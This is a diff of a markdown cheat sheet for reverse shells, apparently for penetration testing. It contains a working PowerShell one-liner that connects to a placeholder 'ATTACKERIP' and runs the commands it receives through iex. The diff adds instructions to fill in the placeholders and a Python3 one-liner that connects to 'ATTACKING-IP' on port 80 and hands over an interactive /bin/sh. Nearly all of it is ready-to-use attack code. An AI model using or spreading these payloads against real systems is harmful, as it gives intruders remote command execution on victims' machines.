@@ -6,3 +6,13 @@ In order to get reverse shells working on Windows, you have to go into the Windo
 ```powershell
 $client = New-Object System.Net.Sockets.TCPClient('ATTACKERIP',ATTACKERPORT); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
 ```
+
+Just replace the above ATTACKERIP with the IP of the device to use the reverse shell and the ATTACKERPORT for the port for the reverse shell.
+
+# Python Reverse Shells
+Python3 is pretty standard on most Linux distros, so having this in your back pocket can come in handy. Here is an example of a Python reverse shell:
+
+```python
+python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("ATTACKING-IP",80));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+
+```
